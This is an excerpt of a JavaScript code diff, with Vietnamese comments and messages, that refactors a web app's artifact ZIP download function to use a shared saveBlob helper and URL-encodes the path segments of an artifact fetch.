+        const r = await apiFetch(`/workflow/${wid}/artifacts/${encodeURIComponent(role)}/${encodeURIComponent(f.filename)}`);
         if (!r.ok) { missing++; return; }
         const d = await r.json();
         folder.file(f.filename, d.content);
@@ -2446,16 +2792,7 @@ async function downloadRoleZip(role) {
     }));
     if (missing === files.length) { toast('✗ Không tải được file nào — thử lại sau.', 'err'); return; }
     const blob = await zip.generateAsync({ type: 'blob' });
-    const url  = URL.createObjectURL(blob);
-    // Anchor phải nằm trong DOM thì click() mới chắc chắn tải được (Firefox); gỡ anchor ngay,
-    // nhưng chỉ thu hồi object URL sau REVOKE_DELAY_MS — revoke sớm (ngay sau click() hoặc
-    // khi zip lớn / máy chậm) có thể hủy tải trước khi trình duyệt đọc xong blob.
-    const a    = document.createElement('a');
-    a.href = url; a.download = `${role}-artifacts.zip`; a.style.display = 'none';
-    document.body.appendChild(a);
-    a.click();
-    a.remove();
-    setTimeout(() => URL.revokeObjectURL(url), REVOKE_DELAY_MS);
+    saveBlob(blob, `${role}-artifacts.zip`);
     if (missing) toast(`⚠ Đã tải ${role}-artifacts.zip — thiếu ${missing}/${files.length} file không tải được.`, 'warn');
     else toast(`✓ Đã tải ${role}-artifacts.zip`, 'ok');
   } catch (e) { toast(`✗ Lỗi: ${e.message}`, 'err'); }
